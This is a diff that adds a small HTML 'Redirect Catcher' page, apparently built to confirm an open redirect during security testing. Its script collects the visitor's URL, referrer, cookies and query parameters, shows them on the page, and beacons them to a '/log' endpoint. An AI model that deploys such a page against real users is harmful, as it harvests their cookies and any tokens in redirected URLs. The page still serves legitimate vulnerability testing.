@@ -1,0 +1,35 @@
+<!DOCTYPE html>
+<html>
+<head>
+<title>Redirect Catcher</title>
+<script>
+// Log all incoming redirect data
+(function(){
+  var data = {
+    url: window.location.href,
+    referrer: document.referrer,
+    cookies: document.cookie,
+    timestamp: new Date().toISOString(),
+    params: Object.fromEntries(new URLSearchParams(window.location.search))
+  };
+  
+  // Display on page
+  document.addEventListener('DOMContentLoaded', function(){
+    document.getElementById('data').textContent = JSON.stringify(data, null, 2);
+  });
+  
+  // Send to webhook if available
+  try {
+    navigator.sendBeacon('/log', JSON.stringify(data));
+  } catch(e){}
+})();
+</script>
+</head>
+<body>
+<h1>&#x2705; Redirect Successful</h1>
+<p>If you see this page, the open redirect vulnerability is confirmed.</p>
+<pre id="data">Loading...</pre>
+<p><small>Referrer: <span id="ref"></span></small></p>
+<script>document.getElementById('ref').textContent = document.referrer || 'none';</script>
+</body>
+</html>
